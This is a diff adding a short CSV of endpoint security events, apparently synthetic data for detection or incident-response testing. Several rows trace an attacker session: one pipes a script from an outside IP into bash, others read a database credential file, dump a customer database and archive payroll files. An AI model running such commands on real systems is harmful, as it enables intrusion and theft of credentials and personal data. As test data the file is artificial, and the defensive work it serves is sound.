@@ -1,0 +1,8 @@
+event_id,timestamp,host,username,process_name,pid,parent_process,parent_pid,command_line,file_path,file_sensitivity,action
+END-001,2026-11-30T08:08:00,ws-alice,alice,chrome.exe,2104,explorer.exe,1020,chrome.exe --profile-directory=Default,/home/alice/reports/q3.pdf,normal,access
+END-002,2026-11-30T08:16:00,app-srv-01,bob,git,4410,bash,4380,git pull origin main,/srv/app/repo/config.yaml,normal,access
+END-003,2026-11-30T08:44:00,web-srv-01,jsmith,bash,8801,sshd,1120,/bin/bash -i,,normal,execute
+END-004,2026-11-30T08:45:00,web-srv-01,jsmith,curl,8815,bash,8801,curl -s http://91.214.124.77/stage2.sh | bash,/tmp/.cache_upd,high,execute
+END-005,2026-11-30T08:50:00,web-srv-01,jsmith,cat,8840,bash,8801,cat /etc/app/db_creds.env,/etc/app/db_creds.env,critical,access
+END-006,2026-11-30T08:58:00,db-srv-01,jsmith,pg_dump,9102,sshd,2201,pg_dump -U postgres customer_records > /tmp/dump.sql,/tmp/dump.sql,critical,access
+END-007,2026-11-30T09:08:00,fin-srv-01,jsmith,tar,9511,cmd.exe,9400,tar -czf /tmp/payroll_2026.tar.gz /srv/finance/payroll_2026.xlsx,/srv/finance/payroll_2026.xlsx,critical,access
